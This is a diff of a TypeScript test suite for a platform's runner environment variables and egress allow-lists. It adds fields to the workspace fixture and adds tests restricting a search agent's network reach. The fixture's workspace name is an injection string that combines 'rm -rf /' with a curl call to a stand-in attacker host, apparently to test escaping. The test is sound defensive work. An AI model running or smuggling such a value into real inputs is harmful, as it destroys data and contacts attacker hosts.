@@ -65,6 +65,7 @@ function workspace(over: Partial<WorkspaceRow> = {}): WorkspaceRow {
     name: '"; rm -rf / # $(curl evil.example)',
     ownerUserId: '01970000-0000-7000-8000-0000000000bb',
     kind: 'interactive',
+    threadOf: null,
     specProjectId: null,
     nextWakeAt: null,
     resourceClass: 'small',
@@ -87,6 +88,7 @@ function workspace(over: Partial<WorkspaceRow> = {}): WorkspaceRow {
     deletedAt: null,
     suspendedAt: null,
     ownMachineId: null,
+    ownMachinePoolId: null,
     ...over,
   }
 }
@@ -152,6 +154,16 @@ describe('runnerEnv (PLT-07 step 5)', () => {
     const config = loadConfig({ ...BASE, RUNNER_OTLP_ENDPOINT: 'http://otel-collector:4318' })
     expect(runnerEnv(config, new FakeRunnerProvider(), ctx()).NEXGILE_RUNNER_OTLP_ENDPOINT).toBe('http://otel-collector:4318')
     expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx())).not.toHaveProperty('NEXGILE_RUNNER_OTLP_ENDPOINT')
+  })
+
+  test('NEXGILE_RUNNER_EXTENSION_STORE_URL only when RUNNER_EXTENSION_STORE_URL is set', () => {
+    expect(runnerEnv(loadConfig({ ...BASE, RUNNER_EXTENSION_STORE_URL: 'https://extensions.example.com' }), new FakeRunnerProvider(), ctx()).NEXGILE_RUNNER_EXTENSION_STORE_URL).toBe('https://extensions.example.com')
+    expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx())).not.toHaveProperty('NEXGILE_RUNNER_EXTENSION_STORE_URL')
+  })
+
+  test('NEXGILE_RUNNER_LAYERS_URL only when RUNNER_LAYERS_URL is set', () => {
+    expect(runnerEnv(loadConfig({ ...BASE, RUNNER_LAYERS_URL: 'https://mirror.example.com/layers' }), new FakeRunnerProvider(), ctx()).NEXGILE_RUNNER_LAYERS_URL).toBe('https://mirror.example.com/layers')
+    expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx())).not.toHaveProperty('NEXGILE_RUNNER_LAYERS_URL')
   })
 
   test('NEXGILE_EGRESS_PRIVATE_ALLOW: staging and the test organisations only; never in production or development', () => {
@@ -227,6 +239,24 @@ describe('the egress allow-list (RUN-09 step 3)', () => {
     expect(list.slice(0, STARTING_EGRESS_HOSTS.length)).toEqual([...STARTING_EGRESS_HOSTS])
     expect(list.slice(STARTING_EGRESS_HOSTS.length)).toEqual(['git.acme.example', 'kind.example.com', 'gitlab.acme.example:8443'])
     expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx()).NEXGILE_EGRESS_ALLOWED_DOMAINS.split(',')).toEqual(egressAllowList(ctx()))
+  })
+
+  test('SCN-2: the runner of a search reaches the hosts of its workspace and nothing else: no registry, no host of the organisation', () => {
+    const config = loadConfig(BASE)
+    const provider = new FakeRunnerProvider()
+    const hosts = { orgEgressHosts: ['npm.acme.example'], workspaceEgressHosts: ['github.com', 'api.deepseek.com'] }
+    removers.push(registerRunnerEgressHosts('interactive', () => ['kind.example.com']))
+    const search = runnerEnv(config, provider, ctx({ workspace: workspace({ kind: 'search_agent' }), ...hosts }))
+    expect([search.NEXGILE_EGRESS_ALLOWED_DOMAINS, search.NEXGILE_EGRESS_ONLY_LISTED]).toEqual(['github.com,api.deepseek.com', '1'])
+    // with nothing known it reaches nothing, and not everything
+    expect(runnerEnv(config, provider, ctx({ workspace: workspace({ kind: 'search_agent' }) }))).toMatchObject({ NEXGILE_EGRESS_ALLOWED_DOMAINS: '', NEXGILE_EGRESS_ONLY_LISTED: '1' })
+    for (const kind of ['interactive', 'review_agent', 'specs_agent', 'studio_agent'] as const) {
+      const env = runnerEnv(config, provider, ctx({ workspace: workspace({ kind }), ...hosts }))
+      expect(env.NEXGILE_EGRESS_ONLY_LISTED, kind).toBeUndefined()
+      expect(env.NEXGILE_EGRESS_ALLOWED_DOMAINS, kind).toContain('registry.npmjs.org')
+    }
+    // and nothing opens the reader of public pages for it
+    expect(Object.keys(search).filter((name) => /BROWSE_SECRET|WEB_SEARCH/.test(name))).toEqual([])
   })
 
   test("RUN-19: a connection's host as the runner reaches it: loopback names become host.docker.internal in a Docker runner, nothing else changes", () => {
